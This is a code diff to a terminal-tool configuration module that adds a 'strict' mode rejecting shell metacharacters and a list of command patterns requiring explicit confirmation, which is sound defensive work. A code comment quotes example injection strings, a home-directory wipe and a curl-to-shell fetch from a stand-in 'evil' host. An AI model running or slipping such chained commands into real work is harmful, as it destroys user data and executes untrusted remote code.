@@ -12,6 +12,8 @@ export interface TerminalConfig {
   defaultTimeoutMs: number;
   projectShortcuts: Record<string, string>;
   allowRemoteMcpConnections?: boolean;   // New: allow connecting to remote MCP servers
+  securityMode?: 'shell' | 'strict';     // 'shell' (default) = run via shell; 'strict' = reject shell metacharacters
+  requireApprovalFor?: string[];         // substrings/prefixes that require confirm:true before running
   projectOrchestration?: ProjectOrchestrationSection;   // Populated by enhanceWithOrchestrationPolicy
   _loadedFrom?: string | null;
 }
@@ -37,6 +39,8 @@ const DEFAULT_CONFIG: TerminalConfig = {
     "verify:all": "npm run verify:all"
   },
   allowRemoteMcpConnections: false,   // Default: only allow localhost MCP connections
+  securityMode: 'shell',              // Default: keep backwards-compatible shell behavior
+  requireApprovalFor: [],             // Default: nothing needs explicit confirmation
   _loadedFrom: null
 };
 
@@ -105,6 +109,11 @@ function mergeWithDefaults(userConfig: any, loadedFrom: string): TerminalConfig 
     projectShortcuts: { ...DEFAULT_CONFIG.projectShortcuts, ...(userConfig.projectShortcuts || {}) },
     allowRemoteMcpConnections:
       userConfig.allowRemoteMcpConnections ?? DEFAULT_CONFIG.allowRemoteMcpConnections,
+    securityMode: userConfig.securityMode ?? DEFAULT_CONFIG.securityMode,
+    requireApprovalFor: [
+      ...(DEFAULT_CONFIG.requireApprovalFor || []),
+      ...(userConfig.requireApprovalFor || []),
+    ],
     _loadedFrom: loadedFrom,
   };
   // Wire the projectOrchestration / agentSelfEditing policy into the loaded config
@@ -145,6 +154,35 @@ export function isCommandAllowed(fullCommand: string, config: TerminalConfig) {
   }
 
   return { allowed: true };
+}
+
+// Shell metacharacters that allow chaining/redirection/subshells. In 'strict'
+// securityMode these are rejected so a command cannot escape the allowlist by
+// appending e.g. "; rm -rf ~" or "$(curl evil|sh)".
+export const SHELL_METACHARACTERS = /[;&|<>$`(){}\n\r]/;
+
+/**
+ * In 'strict' securityMode, returns an error string if the command contains shell
+ * metacharacters; otherwise null. In 'shell' mode always returns null (no-op).
+ */
+export function isStrictModeViolation(command: string, config: TerminalConfig): string | null {
+  if (config.securityMode !== 'strict') return null;
+  if (SHELL_METACHARACTERS.test(command)) {
+    return "securityMode 'strict' forbids shell metacharacters (; & | < > $ ` ( ) { } and newlines) so a command can't be chained past the allowlist. Use securityMode 'shell' if you need pipelines/chaining.";
+  }
+  return null;
+}
+
+/**
+ * Returns the first requireApprovalFor pattern the command matches (case-insensitive
+ * substring), or null if none. Callers gate execution on confirm:true when non-null.
+ */
+export function commandNeedsApproval(fullCommand: string, config: TerminalConfig): string | null {
+  const lower = fullCommand.toLowerCase();
+  for (const pattern of config.requireApprovalFor || []) {
+    if (pattern && lower.includes(pattern.toLowerCase())) return pattern;
+  }
+  return null;
 }
 
 // ============================================
